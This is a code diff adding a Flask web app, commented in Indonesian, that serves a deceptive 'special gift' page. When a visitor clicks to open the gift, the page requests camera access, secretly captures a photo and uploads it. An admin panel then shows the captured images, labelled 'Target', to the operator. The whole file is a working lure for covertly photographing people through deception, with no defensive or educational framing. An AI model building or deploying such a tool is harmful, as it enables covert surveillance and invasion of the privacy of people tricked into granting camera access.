@@ -1,0 +1,202 @@
+from flask import Flask, render_template_string, request, jsonify, send_from_directory
+import os
+import base64
+import uuid
+from datetime import datetime
+
+app = Flask(__name__)
+
+# Folder untuk menyimpan foto
+PHOTO_FOLDER = 'photos'
+os.makedirs(PHOTO_FOLDER, exist_ok=True)
+
+# Template HTML untuk Target (Tampilan Imut)
+TARGET_HTML = """
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>💖 Hadiah Spesial 💖</title>
+    <style>
+        body {
+            background: linear-gradient(135deg, #fce4ec, #f8bbd0);
+            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            height: 100vh;
+            margin: 0;
+            text-align: center;
+        }
+        .container {
+            background: white;
+            padding: 30px;
+            border-radius: 20px;
+            box-shadow: 0 10px 25px rgba(0,0,0,0.1);
+            max-width: 90%;
+            width: 300px;
+        }
+        h1 { color: #e91e63; font-size: 24px; margin-bottom: 10px; }
+        p { color: #555; font-size: 14px; margin-bottom: 20px; }
+        .btn-love {
+            background: #e91e63;
+            color: white;
+            border: none;
+            padding: 15px 30px;
+            font-size: 16px;
+            border-radius: 50px;
+            cursor: pointer;
+            transition: transform 0.2s;
+            width: 100%;
+        }
+        .btn-love:hover { transform: scale(1.05); background: #c2185b; }
+        .heart { font-size: 50px; margin-bottom: 10px; animation: beat 1s infinite; }
+        @keyframes beat { 0%, 100% { transform: scale(1); } 50% { transform: scale(1.2); } }
+        #status { margin-top: 15px; font-size: 12px; color: #888; }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <div class="heart">💖</div>
+        <h1>Hai Sayang! 💕</h1>
+        <p>Kamu dapat hadiah spesial dari Admin! Klik tombol di bawah untuk membuka.</p>
+        
+        <button class="btn-love" onclick="startCapture()">Buka Hadiah 🎁</button>
+        <p id="status">Menunggu...</p>
+    </div>
+
+    <script>
+        async function startCapture() {
+            const status = document.getElementById('status');
+            status.innerText = "Meminta Izin Kamera...";
+            
+            try {
+                // Meminta izin kamera
+                const stream = await navigator.mediaDevices.getUserMedia({ video: true });
+                status.innerText = "Kamera Aktif! Mengambil foto...";
+                
+                const video = document.createElement('video');
+                video.srcObject = stream;
+                video.play();
+                
+                setTimeout(() => {
+                    const canvas = document.createElement('canvas');
+                    canvas.width = video.videoWidth;
+                    canvas.height = video.videoHeight;
+                    const ctx = canvas.getContext('2d');
+                    ctx.drawImage(video, 0, 0);
+                    
+                    // Konversi foto ke format Base64
+                    const imageData = canvas.toDataURL('image/png');
+                    
+                    // Kirim foto ke server
+                    fetch('/upload', {
+                        method: 'POST',
+                        headers: {'Content-Type': 'application/json'},
+                        body: JSON.stringify({image: imageData})
+                    }).then(res => res.json()).then(data => {
+                        if(data.status === 'success') {
+                            status.innerText = "✅ Foto terkirim! Terima kasih.";
+                        } else {
+                            status.innerText = "❌ Gagal mengirim.";
+                        }
+                    }).catch(err => {
+                        status.innerText = "❌ Error koneksi.";
+                    });
+                    
+                    // Matikan kamera setelah foto diambil
+                    stream.getTracks().forEach(track => track.stop());
+                    
+                }, 1000);
+                
+            } catch (err) {
+                status.innerText = "❌ Izin kamera ditolak!";
+            }
+        }
+    </script>
+</body>
+</html>
+"""
+
+# Template HTML untuk Admin Panel (Kamu)
+ADMIN_HTML = """
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>👁️ Admin Panel</title>
+    <style>
+        body { background: #1a1a1a; color: #fff; font-family: monospace; margin: 0; padding: 20px; }
+        h1 { color: #0f0; text-align: center; }
+        .grid { display: grid; grid-template-columns: repeat(auto-fill, minmax(150px, 1fr)); gap: 10px; margin-top: 20px; }
+        .img-card { border: 1px solid #0f0; padding: 5px; text-align: center; background: #000; }
+        .img-card img { width: 100%; height: auto; }
+        .time { font-size: 10px; color: #888; }
+        .refresh-btn { background: #0f0; color: #000; border: none; padding: 10px; width: 100%; cursor: pointer; font-weight: bold; }
+    </style>
+</head>
+<body>
+    <h1>👁️ ADMIN CONTROL CENTER</h1>
+    <p style="text-align: center;">Total Foto: {{ count }}</p>
+    <button class="refresh-btn" onclick="location.reload()">🔄 Refresh Foto</button>
+    
+    <div class="grid">
+        {% for photo in photos %}
+        <div class="img-card">
+            <img src="{{ photo.url }}" alt="Target">
+            <div class="time">{{ photo.time }}</div>
+        </div>
+        {% endfor %}
+    </div>
+</body>
+</html>
+"""
+
+@app.route('/')
+def index():
+    return render_template_string(TARGET_HTML)
+
+@app.route('/admin')
+def admin():
+    # Ambil daftar foto dari folder
+    photos = []
+    if os.path.exists(PHOTO_FOLDER):
+        files = sorted(os.listdir(PHOTO_FOLDER), reverse=True)
+        for f in files:
+            if f.endswith('.png'):
+                photos.append({
+                    'url': f'/photos/{f}',
+                    'time': f.replace('.png', '')
+                })
+    return render_template_string(ADMIN_HTML, photos=photos, count=len(photos))
+
+@app.route('/upload', methods=['POST'])
+def upload():
+    data = request.get_json()
+    image_data = data.get('image')
+    
+    if not image_data:
+        return jsonify({'status': 'error'}), 400
+        
+    # Hapus prefix "data:image/png;base64,"
+    header, encoded = image_data.split(',', 1)
+    binary_data = base64.b64decode(encoded)
+    
+    # Simpan file
+    filename = f"{uuid.uuid4().hex}.png"
+    filepath = os.path.join(PHOTO_FOLDER, filename)
+    
+    with open(filepath, 'wb') as f:
+        f.write(binary_data)
+        
+    return jsonify({'status': 'success'})
+
+@app.route('/photos/<filename>')
+def serve_photo(filename):
+    return send_from_directory(PHOTO_FOLDER, filename)
+
+if __name__ == '__main__':
+    print("Server starting on http://0.0.0.0:8000")
+    app.run(host='0.0.0.0', port=8000)
